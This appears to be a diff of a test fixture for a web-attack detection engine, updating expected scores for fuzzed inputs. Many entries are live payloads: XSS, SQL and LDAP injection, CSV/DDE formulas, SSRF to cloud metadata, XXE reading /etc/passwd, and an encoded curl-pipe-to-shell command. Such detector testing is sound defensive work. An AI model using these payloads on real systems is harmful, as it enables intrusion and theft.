 {"param":"q","value":"<iframe+src=//evil></iframe>","origin":"corpus","expect":{"class":"xss","score":3,"families":["tag"]},"scores":{"xss":[3,["xss.tag_danger","xss.tag_src_ext"]]}},
 {"param":"q","value":"#set($́x=1)","origin":"corpus","expect":null,"scores":{}},
 {"param":"q","value":"#ＵtrⅠ\\x3caselect𝟎Ɤonerror=%3c%0a$Ɤsleep(n\nwhere.h\\x3c`ov[ }#²:〇z%·","origin":"corpus","expect":{"class":"sqli","score":3,"families":["time"]},"scores":{"sqli":[3,["sqli.time"]],"xss":[3,["xss.tag_event"]]}},
-{"param":"q","value":"x\u000b.php;.٣jpg","origin":"corpus","expect":null,"scores":{"upload":[2,["upload.upload_ext"]]}},
+{"param":"q","value":"x\u000b.php;.٣jpg","origin":"corpus","expect":{"class":"upload","score":5,"families":["upload_ext","upload_semicolon"]},"scores":{"upload":[5,["upload.upload_ext","upload.upload_semicolon"]]}},
 {"param":"q","value":"­%3cＵ*wherejndi*dİonerror=\u001f script6\t teʰ","origin":"corpus","expect":{"class":"xss","score":3,"families":["event"]},"scores":{"xss":[3,["xss.tag_event"]]}},
 {"param":"Next","value":"}\"0x41414141𝟎%3conerror=ln'Ｕ{-́`../Ｕhttp://;　p${ or} fmonerror=and{","origin":"corpus","expect":{"class":"xss","score":3,"families":["event"]},"scores":{"xss":[3,["xss.tag_event"]],"traversal":[3,["traversal.dotdot"]],"ssti":[1,["ssti.tpl_delims"]]}},
 {"param":null,"value":"y\u0000sleep()c\u001d&lt;and`","origin":"corpus","expect":{"class":"sqli","score":3,"families":["time"]},"scores":{"sqli":[3,["sqli.time"]],"traversal":[2,["traversal.null_byte"]],"xxe":[1,["xxe.entity_ref"]],"fuzz":[3,["fuzz.null_byte"]]}},
@@ -2390,7 +2390,7 @@
 {"param":null,"value":"=\\x3c9e{{tªbascript²℘]\\w\u001fhttp://*../&p'Ⅰa8n\u0000o^","origin":"corpus","expect":{"class":"traversal","score":5,"families":["dotdot","nullbyte"]},"scores":{"traversal":[5,["traversal.dotdot","traversal.null_byte"]],"fuzz":[3,["fuzz.null_byte"]]}},
 {"param":null,"value":"[$ /k? (i[‍﻿where/~%3cwa{or%3c ٣","origin":"corpus","expect":null,"scores":{}},
 {"param":"q","value":"éor'from​ั../`\td9j$]x&lt;onerror=oandm\f(·­ª๐bh","origin":"corpus","expect":{"class":"xss","score":3,"families":["event"]},"scores":{"xss":[3,["xss.tag_event"]],"traversal":[3,["traversal.dotdot"]],"xxe":[1,["xxe.entity_ref"]]}},
-{"param":"q","value":"=cmd|'/Ccalc'!A0","origin":"corpus","expect":{"class":"csvi","score":6,"families":["csv_dde_tail","csv_formula"]},"scores":{"csvi":[6,["csvi.csv_formula","csvi.csv_dde_tail"]]}},
+{"param":"q","value":"=cmd|'/Ccalc'!A0","origin":"corpus","expect":{"class":"csvi","score":9,"families":["csv_dde_tail","csv_formula","dde_prog"]},"scores":{"csvi":[9,["csvi.csv_formula","csvi.csv_dde_tail","csvi.dde_prog"]]}},
 {"param":"next\u001f","value":"y%3cc&ʰnscript","origin":"corpus","expect":null,"scores":{}},
 {"param":"q","value":"25‍","origin":"corpus","expect":null,"scores":{}},
 {"param":"next\u001f","value":"where²union\u000b../]and?onerror=$0x41414141c[ʰandᲉ2z../select|<́4[7#script6-","origin":"corpus","expect":{"class":"traversal","score":3,"families":["dotdot"]},"scores":{"sqli":[1,["sqli.hex_lit"]],"traversal":[3,["traversal.dotdot"]]}},
@@ -2425,7 +2425,7 @@
 {"param":"q","value":" ^ié\"‍select\\x3c","origin":"corpus","expect":null,"scores":{}},
 {"param":"Key","value":"\u000b\u001cl٣)andᲉvjndik\u001c﻿!\u000b","origin":"corpus","expect":null,"scores":{}},
 {"param":"q","value":"a;ls\n -la","origin":"corpus","expect":{"class":"cmdi","score":8,"families":["bare","chain"]},"scores":{"cmdi":[8,["cmdi.chain2","cmdi.bare_ls","cmdi.chain"]]}},
-{"param":"q","value":"=cmd|'\n\f/C calc'!A0","origin":"corpus","expect":{"class":"csvi","score":6,"families":["csv_dde_tail","csv_formula"]},"scores":{"csvi":[6,["csvi.csv_formula","csvi.csv_dde_tail"]]}},
+{"param":"q","value":"=cmd|'\n\f/C calc'!A0","origin":"corpus","expect":{"class":"csvi","score":9,"families":["csv_dde_tail","csv_formula","dde_prog"]},"scores":{"csvi":[9,["csvi.csv_formula","csvi.csv_dde_tail","csvi.dde_prog"]]}},
 {"param":"q","value":"\nhttp://169.254.169.254/latest/meta-data/","origin":"corpus","expect":{"class":"ssrf","score":6,"families":["ssrf_loopback","ssrf_metadata"]},"scores":{"ssrf":[6,["ssrf.ssrf_loopback","ssrf.ssrf_metadata"]]}},
 {"param":"\u001cnext","value":"ſ๐ัr\\whscript/\\x3c𝟎}vorg&lt;K6)&　〇 Ｕ,Ɤ1{\n𐐀t0x41414141〇Ⅰ힣${b<${","origin":"corpus","expect":null,"scores":{"xxe":[1,["xxe.entity_ref"]]}},
 {"param":"q","value":"http%3a%2f%2fabc%2eoast%2efun%2fx","origin":"corpus","expect":{"class":"ssrf","score":3,"families":["ssrf_oast"]},"scores":{"ssrf":[3,["ssrf.ssrf_oast"]]}},
@@ -2447,7 +2447,7 @@
 {"param":"\u001fnext","value":"*andd<from=h℘Ⓐ%0a`?0x41414141;onerror=0x41414141q_²-+x​　Ⅰselect9\\wK^o𐐀/k!8\"","origin":"corpus","expect":{"class":"xss","score":3,"families":["event"]},"scores":{"sqli":[1,["sqli.hex_lit"]],"xss":[3,["xss.tag_event"]]}},
 {"param":null,"value":"g\\\u001d;,?rjndi^Ｕ${Ɤ_../́\u001fg\\\u001d;,?rjndi^Ｕ${Ɤ_../́","origin":"corpus","expect":{"class":"traversal","score":3,"families":["dotdot"]},"scores":{"traversal":[3,["traversal.dotdot"]]}},
 {"param":"q","value":"·; cat /etc/pas‍swd","origin":"corpus","expect":{"class":"cmdi","score":9,"families":["bare","chain"]},"scores":{"cmdi":[9,["cmdi.chain2","cmdi.bare_unix","cmdi.chain"]]}},
-{"param":"RETURN_URL","value":"&#97;.php%00.png","origin":"corpus","expect":{"class":"upload","score":5,"families":["upload_ext","upload_nullbyte"]},"scores":{"xss":[1,["xss.entity_enc"]],"traversal":[2,["traversal.null_byte"]],"upload":[5,["upload.upload_nullbyte","upload.upload_ext"]],"fuzz":[3,["fuzz.null_byte"]]}},
+{"param":"RETURN_URL","value":"&#97;.php%00.png","origin":"corpus","expect":{"class":"upload","score":8,"families":["upload_ext","upload_nullbyte","upload_sep_img"]},"scores":{"xss":[1,["xss.entity_enc"]],"traversal":[2,["traversal.null_byte"]],"upload":[8,["upload.upload_nullbyte","upload.upload_ext","upload.upload_sep_img"]],"fuzz":[3,["fuzz.null_byte"]]}},
 {"param":null,"value":"from&lt;onerror=é℘w1ʰ𐐀ͺⒶjndiＵ&lt;℘script²cfroma8 K%0aKand1from?","origin":"corpus","expect":{"class":"xss","score":3,"families":["event"]},"scores":{"xss":[3,["xss.tag_event"]],"xxe":[1,["xxe.entity_ref"]]}},
 {"param":null,"value":" //x","origin":"corpus","expect":null,"scores":{}},
 {"param":"q","value":"onerror={{wherew/𐐀http://|f6@7and\tn[jndi7\\w","origin":"corpus","expect":null,"scores":{}},
@@ -2465,7 +2465,7 @@
 {"param":"q","value":"t0${t힣onerror=<𝟎cand\\wsleep(\f&lt;:;http://","origin":"corpus","expect":null,"scores":{"xxe":[1,["xxe.entity_ref"]]}},
 {"param":"q","value":" lsleep(\u001c-unionwhereselectjndi(%3c,{{p_+gjndiwhere\\x3ci.i​","origin":"corpus","expect":null,"scores":{}},
 {"param":"__proto__","value":"2 m","origin":"corpus","expect":{"class":"protopol","score":3,"families":["proto_key"]},"scores":{"protopol":[3,["protopol.proto_key"]]}},
-{"param":"q","value":"=cmd|' /C calc'!A0\\xe9","origin":"corpus","expect":{"class":"csvi","score":6,"families":["csv_dde_tail","csv_formula"]},"scores":{"csvi":[6,["csvi.csv_formula","csvi.csv_dde_tail"]]}},
+{"param":"q","value":"=cmd|' /C calc'!A0\\xe9","origin":"corpus","expect":{"class":"csvi","score":9,"families":["csv_dde_tail","csv_formula","dde_prog"]},"scores":{"csvi":[9,["csvi.csv_formula","csvi.csv_dde_tail","csvi.dde_prog"]]}},
 {"param":"q","value":"&#x\\x3c\u001e3fp+&#xfrom{0x41414141~","origin":"corpus","expect":null,"scores":{"sqli":[1,["sqli.hex_lit"]]}},
 {"param":null,"value":"q\u001fé/%09/evil.com","origin":"corpus","expect":null,"scores":{}},
 {"param":null,"value":"\u001fhttp://127.0.0.1:8080/admin","origin":"corpus","expect":{"class":"ssrf","score":3,"families":["ssrf_loopback"]},"scores":{"ssrf":[3,["ssrf.ssrf_loopback"]]}},
@@ -2514,7 +2514,7 @@
 {"param":"q","value":"'\u001for\u001f'1'='1","origin":"corpus","expect":{"class":"sqli","score":14,"families":["boolean","quote"]},"scores":{"sqli":[14,["sqli.cmp_str","sqli.quote_break","sqli.bool_num","sqli.bool_str","sqli.taut_quoted"]]}},
 {"param":null,"value":"data:text/html,x\u001fdata:text/html,x","origin":"corpus","expect":{"class":"xss","score":3,"families":["scheme"]},"scores":{"xss":[3,["xss.js_scheme"]],"redirect":[3,["redirect.redir_scheme"]]}},
 {"param":"q","value":" z²éİ  @select(\u0000$q﻿`_5힣\\w᠎x๐᠎r7selectonerror=c[}\t²","origin":"corpus","expect":{"class":"fuzz","score":3,"families":["nullbyte"]},"scores":{"traversal":[2,["traversal.null_byte"]],"fuzz":[3,["fuzz.null_byte"]]}},
-{"param":"q","value":"admin)(&(1=1℘","origin":"corpus","expect":{"class":"ldapi","score":6,"families":["ldap_break"]},"scores":{"ldapi":[6,["ldapi.ldap_break","ldapi.ldap_composite"]]}},
+{"param":"q","value":"admin)(&(1=1℘","origin":"corpus","expect":{"class":"ldapi","score":4,"families":["ldap_break"]},"scores":{"ldapi":[4,["ldapi.ldap_break","ldapi.ldap_composite"]]}},
 {"param":"q","value":"&lt;../%0awhere\u0000\\x3cmsor&lt;;or${'<Ⅰ\u001dscript /q","origin":"corpus","expect":{"class":"traversal","score":5,"families":["dotdot","nullbyte"]},"scores":{"traversal":[5,["traversal.dotdot","traversal.null_byte"]],"xxe":[1,["xxe.entity_ref"]],"fuzz":[3,["fuzz.null_byte"]]}},
 {"param":null,"value":"user[$ne]\u001f\\\\evil.com","origin":"corpus","expect":{"class":"nosqli","score":3,"families":["nosql_op_key"]},"scores":{"nosqli":[3,["nosqli.nosql_op_key"]]}},
 {"param":"q","value":"iͺonerror=jndior8nv0http://٣ *𐐀᠎{{43script%3c²\fsleep(\fé² ^\n=","origin":"corpus","expect":{"class":"sqli","score":3,"families":["time"]},"scores":{"sqli":[3,["sqli.time"]]}},
@@ -2575,7 +2575,7 @@
 {"param":"q","value":"ACed0005","origin":"corpus","expect":{"class":"deser","score":3,"families":["java_hex"]},"scores":{"deser":[3,["deser.java_hex"]]}},
 {"param":"q","value":"%2522%253e%253csvg%2520onload%253dalert%25281%2529%253e","origin":"corpus","expect":{"class":"xss","score":9,"families":["breakout","call","event","tag"]},"scores":{"xss":[9,["xss.tag_event","xss.tag_danger","xss.attr_breakout","xss.attr_event","xss.alert_call"]]}},
 {"param":null,"value":"ne\u001fxt\u001f%0aorั1　²　iunionⅠ onerror=%0a\\x3c<'$f%0a where#i=+éor>𝟎Ⅰ>aʰfrom","origin":"corpus","expect":null,"scores":{}},
-{"param":"q","value":"*)(u᠎id=*))(|(uid=*","origin":"corpus","expect":{"class":"ldapi","score":8,"families":["ldap_break","ldap_wild_close"]},"scores":{"ldapi":[8,["ldapi.ldap_break","ldapi.ldap_wild_close","ldapi.ldap_composite"]]}},
+{"param":"q","value":"*)(u᠎id=*))(|(uid=*","origin":"corpus","expect":{"class":"ldapi","score":6,"families":["ldap_break","ldap_wild_close"]},"scores":{"ldapi":[6,["ldapi.ldap_break","ldapi.ldap_wild_close","ldapi.ldap_composite"]]}},
 {"param":"q","value":"whereu4y\t\u001f٣{\u001e \\wz$'td&#xorᲉzselect(　from(\\๐๐scriptpscriptꟋ0x41414141!../[../or]","origin":"corpus","expect":{"class":"traversal","score":3,"families":["dotdot"]},"scores":{"sqli":[1,["sqli.hex_lit"]],"traversal":[3,["traversal.dotdot"]]}},
 {"param":"q","value":"\u001eaced0005","origin":"corpus","expect":{"class":"deser","score":3,"families":["java_hex"]},"scores":{"deser":[3,["deser.java_hex"]]}},
 {"param":"\u001cnext","value":"z&#x\u000bⒶh́up,힣7j\u001eéัpfrom jndiz᠎../᠎","origin":"corpus","expect":{"class":"traversal","score":3,"families":["dotdot"]},"scores":{"traversal":[3,["traversal.dotdot"]]}},
@@ -2652,7 +2652,7 @@
 {"param":"q","value":"𝟎ั=)sleep(;\u001ce\torn${dwhere'z ${aＵั\u001ew0}","origin":"corpus","expect":{"class":"sqli","score":3,"families":["time"]},"scores":{"sqli":[3,["sqli.time"]],"ssti":[1,["ssti.tpl_delims"]]}},
 {"param":"\u001fnext","value":"a.﻿php%00.png","origin":"corpus","expect":{"class":"fuzz","score":3,"families":["nullbyte"]},"scores":{"traversal":[2,["traversal.null_byte"]],"fuzz":[3,["fuzz.null_byte"]]}},
 {"param":"next","value":"‍{{7*7}}İ","origin":"corpus","expect":{"class":"ssti","score":4,"families":["tpl_arith","tpl_delims"]},"scores":{"ssti":[4,["ssti.tpl_arith","ssti.tpl_delims"]]}},
-{"param":"q","value":"ad​min)(&(1=1","origin":"corpus","expect":{"class":"ldapi","score":6,"families":["ldap_break"]},"scores":{"ldapi":[6,["ldapi.ldap_break","ldapi.ldap_composite"]]}},
+{"param":"q","value":"ad​min)(&(1=1","origin":"corpus","expect":{"class":"ldapi","score":4,"families":["ldap_break"]},"scores":{"ldapi":[4,["ldapi.ldap_break","ldapi.ldap_composite"]]}},
 {"param":"q","value":",from","origin":"corpus","expect":null,"scores":{}},
 {"param":"q","value":"expression\u000b(alert(1))İ","origin":"corpus","expect":{"class":"xss","score":4,"families":["call","css"]},"scores":{"xss":[4,["xss.css_expr","xss.alert_call"]]}},
 {"param":"Next","value":"onerror=%3c5vb²0oorand&#x}6z jng4script_1${\" unionqqัʰ〇","origin":"corpus","expect":null,"scores":{"sqli":[2,["sqli.quote_break"]]}},
@@ -2719,13 +2719,13 @@
 {"param":"q","value":"édata:text/plain,x","origin":"corpus","expect":null,"scores":{}},
 {"param":null,"value":"q\u001f..\\..\\windows\\system32\\drivers\\etc\\hosts\n\n","origin":"corpus","expect":{"class":"traversal","score":6,"families":["dotdot","file"]},"scores":{"traversal":[6,["traversal.dotdot","traversal.sensitive_file"]]}},
 {"param":" next ","value":"j6Ɤ\rg0İ{{·)cKั8ͺjndio\u001dé\u001cselectz,ª﻿·&lt;éppg%3c ","origin":"corpus","expect":null,"scores":{"xxe":[1,["xxe.entity_ref"]]}},
-{"param":"q","value":"admin)(&(1=1\r\n","origin":"corpus","expect":{"class":"ldapi","score":6,"families":["ldap_break"]},"scores":{"ldapi":[6,["ldapi.ldap_break","ldapi.ldap_composite"]]}},
+{"param":"q","value":"admin)(&(1=1\r\n","origin":"corpus","expect":{"class":"ldapi","score":4,"families":["ldap_break"]},"scores":{"ldapi":[4,["ldapi.ldap_break","ldapi.ldap_composite"]]}},
 {"param":"q","value":"' or 1=1-- é","origin":"corpus","expect":{"class":"sqli","score":8,"families":["boolean","quote"]},"scores":{"sqli":[8,["sqli.cmp_generic","sqli.quote_break","sqli.bool_num"]]}},
 {"param":"q","value":"^\\w2Ⓐs\u001e:๐\fjndi","origin":"corpus","expect":null,"scores":{}},
 {"param":null,"value":"select:\n\\wＵ·%3c>='·select`　+ ·\\x3cgm·+f𝟎ſ0x414141417 wherea{{onerror=4​\u001c1","origin":"corpus","expect":{"class":"xss","score":3,"families":["event"]},"scores":{"xss":[3,["xss.tag_event"]]}},
 {"param":"q","value":"1\n union select null,2,3 from users","origin":"corpus","expect":{"class":"sqli","score":9,"families":["subquery","union"]},"scores":{"sqli":[9,["sqli.select_struct","sqli.from_obj","sqli.union","sqli.union_tail"]]}},
 {"param":"q","value":"ij́${ 0whereonerror=onerror=%0a%3c?\\x3cor\\x3c­­scriptⒶ#\\w^;sleep(0","origin":"corpus","expect":{"class":"sqli","score":3,"families":["time"]},"scores":{"sqli":[3,["sqli.time"]]}},
-{"param":"q","value":"x〇.php;.jpgK","origin":"corpus","expect":null,"scores":{"upload":[2,["upload.upload_ext"]]}},
+{"param":"q","value":"x〇.php;.jpgK","origin":"corpus","expect":{"class":"upload","score":5,"families":["upload_ext","upload_semicolon"]},"scores":{"upload":[5,["upload.upload_ext","upload.upload_semicolon"]]}},
 {"param":"q","value":"1&amp;semi&semi;&ampnb&#x73;p&semi;drop&AMP;#32;table&amp;nb&#115;p;user&amp#x73&semi;","origin":"corpus","expect":null,"scores":{"xss":[1,["xss.entity_enc"]],"xxe":[1,["xxe.entity_ref"]]}},
 {"param":"q","value":"/*!50000union*/+/*!50000select*/+1,2","origin":"corpus","expect":{"class":"sqli","score":7,"families":["comment","subquery","union"]},"scores":{"sqli":[7,["sqli.select_struct","sqli.union","sqli.version_comment"]]}},
 {"param":null,"value":"x\r\n﻿expression(alert(1))","origin":"corpus","expect":{"class":"xss","score":4,"families":["call","css"]},"scores":{"xss":[4,["xss.css_expr","xss.alert_call"]]}},
@@ -2751,7 +2751,7 @@
 {"param":null,"value":"q\u001fwhere../𝟎~ʰf","origin":"corpus","expect":{"class":"traversal","score":3,"families":["dotdot"]},"scores":{"traversal":[3,["traversal.dotdot"]]}},
 {"param":"user[$ne]","value":"select﻿ * from users where id=1\u001e","origin":"corpus","expect":{"class":"nosqli","score":3,"families":["nosql_op_key"]},"scores":{"sqli":[1,["sqli.from_obj"]],"nosqli":[3,["nosqli.nosql_op_key"]]}},
 {"param":"q","value":"{{᠎9 \u001djo  ]px <zjndiwhere\"","origin":"corpus","expect":null,"scores":{}},
-{"param":"q","value":"aDMiN)(&(1=1","origin":"corpus","expect":{"class":"ldapi","score":6,"families":["ldap_break"]},"scores":{"ldapi":[6,["ldapi.ldap_break","ldapi.ldap_composite"]]}},
+{"param":"q","value":"aDMiN)(&(1=1","origin":"corpus","expect":{"class":"ldapi","score":4,"families":["ldap_break"]},"scores":{"ldapi":[4,["ldapi.ldap_break","ldapi.ldap_composite"]]}},
 {"param":"q","value":"&&\\x20curl\\x20http\\x3a\\x2f\\x2fx\\x2fa\\x2esh\\x20|\\x20sh","origin":"corpus","expect":{"class":"cmdi","score":9,"families":["chain","dl_exec"]},"scores":{"cmdi":[9,["cmdi.chain2","cmdi.chain","cmdi.dl_exec"]]}},
 {"param":" next ","value":"᠎{{7*7}}","origin":"corpus","expect":{"class":"ssti","score":4,"families":["tpl_arith","tpl_delims"]},"scores":{"ssti":[4,["ssti.tpl_arith","ssti.tpl_delims"]]}},
 {"param":null,"value":"\\x41O:8:\"stdClass\":0:{}","origin":"corpus","expect":null,"scores":{}},
@@ -2784,7 +2784,7 @@
 {"param":"file","value":"sleep({{\r\u0000w5\u001c๐%m? x\f\u001dyʰ: *\tf","origin":"corpus","expect":{"class":"sqli","score":3,"families":["time"]},"scores":{"sqli":[3,["sqli.time"]],"traversal":[2,["traversal.null_byte"]],"fuzz":[3,["fuzz.null_byte"]]}},
 {"param":"q","value":"e&#xs\\x3c٣${onerror=·​","origin":"corpus","expect":{"class":"xss","score":3,"families":["event"]},"scores":{"xss":[3,["xss.tag_event"]]}},
 {"param":"q","value":"%3c&lt;​9 w  y\u000b\u0000ojndijndif­","origin":"corpus","expect":{"class":"fuzz","score":3,"families":["nullbyte"]},"scores":{"traversal":[2,["traversal.null_byte"]],"xxe":[1,["xxe.entity_ref"]],"fuzz":[3,["fuzz.null_byte"]]}},
-{"param":"q","value":"é*)(uid=*))(|(uid=*","origin":"corpus","expect":{"class":"ldapi","score":11,"families":["ldap_break","ldap_filter","ldap_wild","ldap_wild_close"]},"scores":{"ldapi":[11,["ldapi.ldap_break","ldapi.ldap_filter","ldapi.ldap_wild_close","ldapi.ldap_composite","ldapi.ldap_attr_wild"]]}},
+{"param":"q","value":"é*)(uid=*))(|(uid=*","origin":"corpus","expect":{"class":"ldapi","score":8,"families":["ldap_break","ldap_filter","ldap_wild","ldap_wild_close"]},"scores":{"ldapi":[8,["ldapi.ldap_break","ldapi.ldap_filter","ldapi.ldap_wild_close","ldapi.ldap_composite","ldapi.ldap_attr_wild"]]}},
 {"param":"file","value":"/%09/evil.com\n","origin":"corpus","expect":null,"scores":{}},
 {"param":"q","value":"where&lt;and〇8ho;bunionhge\\x3cj^7-&^6${","origin":"corpus","expect":null,"scores":{"xxe":[1,["xxe.entity_ref"]]}},
 {"param":"q","value":"%26%23x73%3belect%26Tab%3b%2a%26nbsp%3bfrom%26nbspu%26%23x73%3ber%26%23x73%3b%20where%26Tab%3bid%26%2361%3b1","origin":"corpus","expect":{"class":"cmdi","score":6,"families":["chain"]},"scores":{"cmdi":[6,["cmdi.chain2","cmdi.chain"]],"xss":[1,["xss.entity_enc"]],"xxe":[1,["xxe.entity_ref"]]}},
@@ -2794,7 +2794,7 @@
 {"param":"q","value":"℘sleep(","origin":"corpus","expect":{"class":"sqli","score":3,"families":["time"]},"scores":{"sqli":[3,["sqli.time"]]}},
 {"param":"q","value":"/*x*/http://abc.oast.fun/x/*y*/","origin":"corpus","expect":{"class":"ssrf","score":3,"families":["ssrf_oast"]},"scores":{"ssrf":[3,["ssrf.ssrf_oast"]]}},
 {"param":"q","value":"{\"$where\": \"1\"}","origin":"corpus","expect":{"class":"nosqli","score":3,"families":["nosql_op_json"]},"scores":{"nosqli":[3,["nosqli.nosql_op_json"]]}},
-{"param":"q","value":"*)(UiD=*))(|(UID=*","origin":"corpus","expect":{"class":"ldapi","score":11,"families":["ldap_break","ldap_filter","ldap_wild","ldap_wild_close"]},"scores":{"ldapi":[11,["ldapi.ldap_break","ldapi.ldap_filter","ldapi.ldap_wild_close","ldapi.ldap_composite","ldapi.ldap_attr_wild"]]}},
+{"param":"q","value":"*)(UiD=*))(|(UID=*","origin":"corpus","expect":{"class":"ldapi","score":8,"families":["ldap_break","ldap_filter","ldap_wild","ldap_wild_close"]},"scores":{"ldapi":[8,["ldapi.ldap_break","ldapi.ldap_filter","ldapi.ldap_wild_close","ldapi.ldap_composite","ldapi.ldap_attr_wild"]]}},
 {"param":"q","value":"AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\fAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA","origin":"corpus","expect":null,"scores":{}},
 {"param":"q","value":"x\r\n this.password == 'a'","origin":"corpus","expect":{"class":"nosqli","score":3,"families":["nosql_js"]},"scores":{"nosqli":[3,["nosqli.nosql_js"]]}},
 {"param":"﻿next","value":"y${ ","origin":"corpus","expect":null,"scores":{}},
@@ -2839,7 +2839,7 @@
 {"param":"q","value":"\f[\\'[/%3c\\i\"#Ᲊ${7\\x3c\\x3czonerror=x","origin":"corpus","expect":null,"scores":{}},
 {"param":"q","value":"x\r\n query IntrospectionQuery { __schema { types { name } } }","origin":"corpus","expect":{"class":"graphql","score":3,"families":["gql_introspection"]},"scores":{"graphql":[3,["graphql.gql_introspection"]]}},
 {"param":"q","value":"[]?%onerror=\tand﻿sleep(uniony^𝟎ʰͺ{8(6é𝟎where^℘/ +\r­>c2${ \u001d\r;p","origin":"corpus","expect":{"class":"sqli","score":3,"families":["time"]},"scores":{"sqli":[3,["sqli.time"]]}},
-{"param":"q","value":"=cmd|' /C calc'!A0\n\n","origin":"corpus","expect":{"class":"csvi","score":6,"families":["csv_dde_tail","csv_formula"]},"scores":{"csvi":[6,["csvi.csv_formula","csvi.csv_dde_tail"]]}},
+{"param":"q","value":"=cmd|' /C calc'!A0\n\n","origin":"corpus","expect":{"class":"csvi","score":9,"families":["csv_dde_tail","csv_formula","dde_prog"]},"scores":{"csvi":[9,["csvi.csv_formula","csvi.csv_dde_tail","csvi.dde_prog"]]}},
 {"param":"q","value":"Ⓐe =&lt;q${fromj*a{{ ","origin":"corpus","expect":null,"scores":{"xxe":[1,["xxe.entity_ref"]]}},
 {"param":"q","value":"expression\\x28alert\\x281\\x29)","origin":"corpus","expect":{"class":"xss","score":4,"families":["call","css"]},"scores":{"xss":[4,["xss.css_expr","xss.alert_call"]]}},
 {"param":null,"value":"%7b%26quot%3b%24where%22%26colon%3b%26%2332%3b%26QUOT%3b1%26QUOT%3b%7d","origin":"corpus","expect":null,"scores":{"xss":[1,["xss.entity_enc"]],"xxe":[1,["xxe.entity_ref"]]}},
@@ -2917,7 +2917,7 @@
 {"param":"q","value":"mᲉ7andscriptu℘Ᲊiunion../Ⅰ0x41414141","origin":"corpus","expect":{"class":"traversal","score":3,"families":["dotdot"]},"scores":{"traversal":[3,["traversal.dotdot"]]}},
 {"param":"q","value":"\u001e../ \\*\u001e80‍‍../%0a\u000bwhere&%3cr4chttp://&lt;../K","origin":"corpus","expect":{"class":"traversal","score":3,"families":["dotdot"]},"scores":{"traversal":[3,["traversal.dotdot"]],"xxe":[1,["xxe.entity_ref"]]}},
 {"param":"q","value":"dns%252ednslog%252ecn","origin":"corpus","expect":{"class":"ssrf","score":3,"families":["ssrf_oast"]},"scores":{"ssrf":[3,["ssrf.ssrf_oast"]]}},
-{"param":"q","value":"*)(uid=*))(|(uid=*\n","origin":"corpus","expect":{"class":"ldapi","score":11,"families":["ldap_break","ldap_filter","ldap_wild","ldap_wild_close"]},"scores":{"ldapi":[11,["ldapi.ldap_break","ldapi.ldap_filter","ldapi.ldap_wild_close","ldapi.ldap_composite","ldapi.ldap_attr_wild"]]}},
+{"param":"q","value":"*)(uid=*))(|(uid=*\n","origin":"corpus","expect":{"class":"ldapi","score":8,"families":["ldap_break","ldap_filter","ldap_wild","ldap_wild_close"]},"scores":{"ldapi":[8,["ldapi.ldap_break","ldapi.ldap_filter","ldapi.ldap_wild_close","ldapi.ldap_composite","ldapi.ldap_attr_wild"]]}},
 {"param":"﻿next","value":"javascript:alert(1)","origin":"corpus","expect":{"class":"xss","score":7,"families":["call","scheme"]},"scores":{"xss":[7,["xss.js_scheme","xss.js_scheme_split","xss.alert_call"]],"redirect":[3,["redirect.redir_scheme"]]}},
 {"param":"q","value":"${Ⅰ힣${${and 　<٣{ http://﻿dg{{","origin":"corpus","expect":null,"scores":{}},
 {"param":"q","value":"|4kdv>)\\x3c&}i 0\\x3c﻿jndiＵ\\wi{{t8eſ@\r{../d'","origin":"corpus","expect":{"class":"traversal","score":3,"families":["dotdot"]},"scores":{"traversal":[3,["traversal.dotdot"]]}},
@@ -2969,7 +2969,7 @@
 {"param":"q","value":"\nquery IntrospectionQuery { __schema { types { name } } }","origin":"corpus","expect":{"class":"graphql","score":4,"families":["gql_introspection","gql_op"]},"scores":{"graphql":[4,["graphql.gql_introspection","graphql.gql_op"]]}},
 {"param":"q","value":"sͺ}iª>8or\u001cy","origin":"corpus","expect":null,"scores":{}},
 {"param":"q","value":"o%3cfromhttp://!ǵmꟋandselect ]../from​﻿Ᲊ/l^jndi{{:· %0av\u001f\u001c and\\wwhere­>c4","origin":"corpus","expect":{"class":"traversal","score":3,"families":["dotdot"]},"scores":{"traversal":[3,["traversal.dotdot"]]}},
-{"param":"q","value":"\nadmin)(&(1=1","origin":"corpus","expect":{"class":"ldapi","score":6,"families":["ldap_break"]},"scores":{"ldapi":[6,["ldapi.ldap_break","ldapi.ldap_composite"]]}},
+{"param":"q","value":"\nadmin)(&(1=1","origin":"corpus","expect":{"class":"ldapi","score":4,"families":["ldap_break"]},"scores":{"ldapi":[4,["ldapi.ldap_break","ldapi.ldap_composite"]]}},
 {"param":"q","value":"x\r\n\u000b<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]>","origin":"corpus","expect":{"class":"xxe","score":7,"families":["xxe_entity","xxe_subset"]},"scores":{"cmdi":[3,["cmdi.files"]],"traversal":[6,["traversal.sensitive_file","traversal.file_scheme"]],"xxe":[7,["xxe.xxe_entity","xxe.xxe_subset"]]}},
 {"param":"q","value":"perl&#x20;&AMP;d&#x61;sh&semi;e&amp;#32;&AMP;&#x61;posprint&amp;nb&#115;p1&apos","origin":"corpus","expect":{"class":"cmdi","score":6,"families":["chain"]},"scores":{"cmdi":[6,["cmdi.chain2","cmdi.chain"]],"xss":[1,["xss.entity_enc"]],"xxe":[1,["xxe.entity_ref"]]}},
 {"param":"q","value":"0x41414141)l{&\\w\rl#𐐀\\w~\u001d?../o0, ","origin":"corpus","expect":{"class":"traversal","score":3,"families":["dotdot"]},"scores":{"sqli":[1,["sqli.hex_lit"]],"traversal":[3,["traversal.dotdot"]]}},
@@ -3034,7 +3034,7 @@
 {"param":"﻿next","value":"x\r\n+Set-Cookie:+a=b","origin":"corpus","expect":{"class":"crlf","score":3,"families":["crlf_hi"]},"scores":{"crlf":[3,["crlf.crlf_hi"]]}},
 {"param":"q","value":"..\\..\\window&#x73;\\&#x73;y&#x73;tem32\\drivers\\etc\\host&#x73;","origin":"corpus","expect":{"class":"traversal","score":3,"families":["dotdot"]},"scores":{"xss":[1,["xss.entity_enc"]],"traversal":[3,["traversal.dotdot"]]}},
 {"param":"q","value":"perl﻿ -e 'print 1'᠎","origin":"corpus","expect":null,"scores":{}},
